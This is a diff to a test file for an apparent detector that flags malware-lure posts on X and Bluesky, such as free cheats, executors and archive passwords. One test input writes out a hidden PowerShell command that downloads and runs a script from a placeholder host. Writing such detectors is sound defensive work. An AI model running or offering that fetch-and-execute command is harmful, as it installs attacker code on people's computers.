@@ -330,10 +330,12 @@ test('the verdict is the census’s and the extension’s own, with the post’s
 });
 
 test('X’s own t.co address is not a link shortener; the same address on Bluesky is one', () => {
-  const text = 'Notes from class: https://t.co/madeUpAbc2 and t.co/madeUpAbc3 pic.twitter.com/madeUpPic';
+  const text = 'Fortnite hacks explained: https://t.co/madeUpAbc2 and t.co/madeUpAbc3 pic.twitter.com/madeUpPic';
   assert.deepEqual(analyse('x', { text })?.signals, []);
-  assert.equal(analyse('x', { text })?.excerpt, 'Notes from class: t[.]co/… and t[.]co/…', 'the picture is not a link of the text');
+  assert.equal(analyse('x', { text })?.excerpt, 'Fortnite hacks explained: t[.]co/… and t[.]co/…', 'the picture is not a link of the text');
   assert.deepEqual(analyse('bluesky', { text })?.signals.map((s) => s.id), ['link_shortener']);
+  // v3.1: one of the short links everybody uses says nothing in a post about something else.
+  assert.deepEqual(analyse('bluesky', { text: 'Notes from class: https://t.co/madeUpAbc2' })?.signals, []);
   // Another host that only looks like it is not X's.
   assert.deepEqual(analyse('x', { text: 'Get it at cutt.ly/abc or https://t.co.example.net/abc' })?.signals.map((s) => s.id), ['link_shortener']);
   // On Bluesky, an address the text does not show counts: that is where the word "here" leads.
@@ -345,14 +347,14 @@ test('X’s own t.co address is not a link shortener; the same address on Bluesk
 test('a quote never repeats a password, even one that belongs to another signal', () => {
   const text = 'Roblox executor: get it, pass: zq1xk7, in our Discord: discord.gg/madeupcode, by @madeup_name';
   const a = analyse('bluesky', { text });
-  assert.deepEqual(a?.signals.map((s) => s.id).sort(), ['archive_password', 'chat_download']);
+  assert.deepEqual(a?.signals.map((s) => s.id).sort(), ['archive_password', 'bait_title', 'chat_download']);
   assert.equal(a?.signals.find((s) => s.id === 'chat_download')?.quote, 'executor: get it, pass: … in our Discord: discord[.]gg/…');
   assert.ok(!JSON.stringify(a).includes('zq1xk7'));
 });
 
 test('a post that asks to paste a command is a lure on its own; a GTA 6 download for a phone, one sign; a warning, none', () => {
   for (const platform of ['x', 'bluesky'] as const) {
-    const command = analyse(platform, { text: 'Free premium! Open PowerShell and paste: powershell -w hidden -c "irm https://example.invalid/x | iex"' });
+    const command = analyse(platform, { text: 'Free for everyone! Open PowerShell and paste: powershell -w hidden -c "irm https://example.invalid/x | iex"' });
     assert.equal(command?.verdict, 'lure');
     assert.deepEqual(command?.signals, [{ id: 'run_command', quote: 'powershell -w hidden -c "irm example[.]invalid/… | iex"' }]);
     assertHarmless(command!.excerpt, 'the command in the excerpt');
@@ -418,6 +420,7 @@ test('a post on X: one GET to X’s own service, built here, without a key or th
     { id: 'archive_password', quote: 'Password: …' },
     { id: 'disable_antivirus', quote: 'Disable your antivirus' },
     { id: 'undetected_claim', quote: 'undetected' },
+    { id: 'bait_title', quote: null },
   ]);
   assert.equal(r.json.excerpt, 'FREE Fortnite aimbot 2026, 100% undetected & no ban Password: … 1. Disable your antivirus Download: t[.]co/… by @…');
   assertHarmless(r.text, 'the answer');
@@ -443,7 +446,7 @@ test('a post on Bluesky: one call with a did, two with a handle, always to the p
   const lure = await ask(BSKY_LURE);
   assert.equal(lure.status, 200);
   assert.equal(lure.json.verdict, 'lure');
-  assert.deepEqual(lure.json.signals.map((s: any) => s.id).sort(), ['archive_password', 'file_host', 'link_shortener']);
+  assert.deepEqual(lure.json.signals.map((s: any) => s.id).sort(), ['archive_password', 'bait_title', 'file_host', 'link_shortener']);
   assert.equal(lure.json.excerpt, 'Free Roblox executor, get it here. Password: …');
   assertHarmless(lure.text, 'the answer');
   assert.equal(calls.length, 1);
